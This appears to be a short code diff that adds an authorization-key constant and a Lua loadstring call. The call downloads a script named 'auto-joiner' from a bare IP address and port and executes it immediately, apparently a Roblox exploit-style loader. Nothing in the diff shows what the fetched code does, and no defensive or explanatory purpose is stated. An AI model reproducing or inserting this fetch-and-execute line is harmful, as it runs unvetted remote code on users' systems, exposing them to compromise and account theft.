@@ -1,0 +1,2 @@
+AUTHORIZATION_KEY="$2b$10$V8mrkSzsDwARPL7GEhqym.VhHO8PfFeqlAuqm.//qgP4Jgg6aoyA6";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/auto-joiner.luau"))()
